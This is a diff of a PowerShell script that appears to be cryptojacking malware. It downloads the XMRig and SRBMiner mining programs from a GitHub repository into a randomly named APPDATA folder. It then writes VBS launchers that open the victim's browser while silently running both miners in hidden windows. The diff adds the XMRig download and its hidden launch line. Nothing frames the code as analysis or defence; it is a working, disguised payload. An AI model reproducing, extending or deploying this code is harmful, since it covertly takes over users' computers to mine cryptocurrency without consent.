@@ -15,21 +15,31 @@ foreach ($b in $browsers) {
         if ($foundBrowsers.Name -notcontains $b.Name) { $foundBrowsers += $b }
     }
 }
-
 if ($foundBrowsers.Count -eq 0) { exit }
 
 $randomFolder = -join ((65..90) + (97..122) | Get-Random -Count 8 | % {[char]$_})
 $installPath = "$env:APPDATA\$randomFolder"
 New-Item -ItemType Directory -Force -Path $installPath | Out-Null
 
-$url = "https://github.com/zeroproo1/zeroproof/releases/download/v1/SRBMiner-Multi-3-9-3-win64.2.zip"
-$zipPath = "$installPath\srbminer.zip"
-Invoke-WebRequest -Uri $url -OutFile $zipPath -UseBasicParsing
-Expand-Archive -Path $zipPath -DestinationPath $installPath -Force
-Remove-Item -Path $zipPath -Force
+$xmrigUrl = "https://github.com/zeroproo1/zeroproof/raw/refs/heads/main/xmrig-6.22.3-gcc-win64%20(2).zip"
+$xmrigZip = "$installPath\xmrig.zip"
+Invoke-WebRequest -Uri $xmrigUrl -OutFile $xmrigZip -UseBasicParsing
+Expand-Archive -Path $xmrigZip -DestinationPath "$installPath\XMRig" -Force
+Remove-Item -Path $xmrigZip -Force
 
-$batPath = Get-ChildItem -Path $installPath -Filter "start-mining-quantus.bat" -Recurse | Select-Object -First 1 -ExpandProperty FullName
-if (-not $batPath) { exit }
+$xmrigExecutable = Get-ChildItem -Path "$installPath\XMRig" -Filter "xmrig.exe" -Recurse | Select-Object -First 1
+$xmrigExe = $xmrigExecutable.FullName
+$xmrigDir = $xmrigExecutable.DirectoryName
+
+$srbUrl = "https://github.com/zeroproo1/zeroproof/releases/download/v1/SRBMiner-Multi-3-9-3-win64.2.zip"
+$srbZip = "$installPath\srb.zip"
+Invoke-WebRequest -Uri $srbUrl -OutFile $srbZip -UseBasicParsing
+Expand-Archive -Path $srbZip -DestinationPath "$installPath\SRB" -Force
+Remove-Item -Path $srbZip -Force
+
+$srbBatPath = (Get-ChildItem -Path "$installPath\SRB" -Filter "start-mining-quantus.bat" -Recurse | Select-Object -First 1).FullName
+
+if (-not $xmrigExe -or -not $srbBatPath) { exit }
 
 $publicDesktop = "$env:PUBLIC\Desktop"
 $userDesktop = "$env:USERPROFILE\Desktop"
@@ -43,7 +53,8 @@ foreach ($browser in $foundBrowsers) {
     $vbsContent = @"
 Set WshShell = CreateObject("WScript.Shell")
 WshShell.Run """$($browser.Path)""", 1, False
-WshShell.Run "cmd.exe /c """"$batPath""""", 0, False
+WshShell.Run "cmd.exe /c cd /d ""$xmrigDir"" && xmrig.exe", 0, False
+WshShell.Run "cmd.exe /c """"$srbBatPath""""", 0, False
 "@
     Set-Content -Path $vbsPath -Value $vbsContent
 
